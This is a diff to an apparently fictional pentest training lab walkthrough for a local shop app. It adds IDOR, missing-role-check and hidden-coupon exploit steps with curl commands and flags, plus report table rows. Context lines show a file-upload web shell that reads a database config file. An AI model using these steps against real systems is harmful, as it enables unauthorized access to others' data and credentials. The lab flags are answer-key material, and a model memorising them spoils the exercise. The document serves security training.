@@ -66,6 +66,10 @@ printf 'id; echo ---; cat /opt/chaibazaar/app/data/config/db.conf' > shell.chai
 curl -s -b jar.txt -F "photo=@shell.chai" http://127.0.0.1:8080/admin/upload
 ```
 
+> Running with plain Python instead of Docker? The file is `app/data/config/db.conf`
+> inside the folder where you started the server, and the user flag is
+> `app/data/flags/user_flag.txt`.
+
 The response contains the command output → **command execution as the app user
 (`chaiapp`)**. The user flag is in that user's home:
 
@@ -100,6 +104,37 @@ cat /root/root_flag.txt
 
 ---
 
+## Grey box round
+
+Log in as Asha, open your own order, then change the number:
+
+```bash
+curl -s -c asha.txt -d "username=asha.verma&password=asha-test-1" http://127.0.0.1:8080/login
+curl -s -b asha.txt http://127.0.0.1:8080/order/501     # her own order
+curl -s -b asha.txt http://127.0.0.1:8080/order/502     # Dev's order opens too
+# EXPLOIITLAB{0rd3r_502_1s_n0t_y0urs}
+```
+
+Then log in as staff. The menu shows no manager link, but the page opens:
+
+```bash
+curl -s -c staff.txt -d "username=imran.qureshi&password=staff-test-3" http://127.0.0.1:8080/login
+curl -s -b staff.txt http://127.0.0.1:8080/manager
+# EXPLOIITLAB{h1dd3n_1s_n0t_pr0t3ct3d}
+```
+
+One order is enough as proof. In a real test, do not go on to 503, 504 and the rest.
+
+## White box round
+
+```bash
+grep -n "BOSS100" app/server.py
+curl -s -d "coupon=BOSS100" http://127.0.0.1:8080/cart   # to pay: 0
+# EXPLOIITLAB{c0up0n_l3ft_1n_th3_c0d3}
+```
+
+---
+
 ## Report-style summary (practise writing this)
 
 | # | Finding | Severity | Evidence |
@@ -110,6 +145,9 @@ cat /root/root_flag.txt
 | 4 | Unrestricted file upload → RCE | Critical | `.chai` runs as a command |
 | 5 | Secrets in plaintext (`db.conf`) | High | DB password on disk |
 | 6 | Password reuse (DB = root) | Critical | `su root` with DB password |
+| 7 | Customers can read each other's orders (IDOR) | High | Asha's login opens order 502 |
+| 8 | Manager page has no role check | High | staff login opens `/manager` |
+| 9 | Hidden 100% coupon in the code | Medium | `BOSS100` makes the total 0 |
 
 Always include: what you uploaded, which accounts/passwords you used, and when
 you cleaned up — so the client can match it to their alerts and know it was you,
